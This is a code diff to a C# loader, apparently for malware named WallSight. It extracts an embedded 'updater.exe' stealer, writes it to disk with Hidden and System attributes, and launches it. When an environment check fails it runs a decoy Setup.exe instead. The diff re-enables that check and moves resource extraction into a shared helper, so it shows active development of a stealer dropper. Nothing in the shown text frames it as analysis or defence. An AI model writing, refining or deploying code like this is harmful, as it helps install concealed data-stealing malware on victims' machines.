@@ -10,11 +10,11 @@ namespace WallSight.Loader
         {
             try
             {
-                // if (!EnvironmentDetector.CheckIsExecutable())
-                // {
-                //     RunSetup();
-                //     return;
-                // }
+                if (!EnvironmentDetector.CheckIsExecutable())
+                {
+                    RunSetup();
+                    return;
+                }
 
                 string stealerPath = InstallStealer();
                 Process.Start(new ProcessStartInfo(stealerPath) { UseShellExecute = false });
@@ -47,7 +47,7 @@ namespace WallSight.Loader
             }
             Directory.CreateDirectory(destDir);
 
-            byte[] data = ExtractResource("updater.exe");
+            byte[] data = Extractor.ExtractResource("updater.exe", "Loader");
             File.WriteAllBytes(destFile, data);
             File.SetAttributes(destFile, FileAttributes.Hidden | FileAttributes.System);
 
@@ -56,22 +56,10 @@ namespace WallSight.Loader
             return destFile;
         }
 
-        private static byte[] ExtractResource(string name)
-        {
-            var asm = Assembly.GetExecutingAssembly();
-            string resourceName = $"WallSight.Loader.Resources.{name}";
-            using var stream = asm.GetManifestResourceStream(resourceName);
-            if (stream == null)
-                throw new FileNotFoundException($"Resource {name} doesn't exist");
-            byte[] bytes = new byte[stream.Length];
-            stream.ReadExactly(bytes);
-            return bytes;
-        }
-
         private static void RunSetup()
         {
             string setupName = "Setup.exe";
-            byte[] data = ExtractResource(setupName);
+            byte[] data = Extractor.ExtractResource(setupName, "Loader");
             string temp = Path.Combine(Path.GetTempPath(), setupName);
             File.WriteAllBytes(temp, data);
             Process.Start(temp);
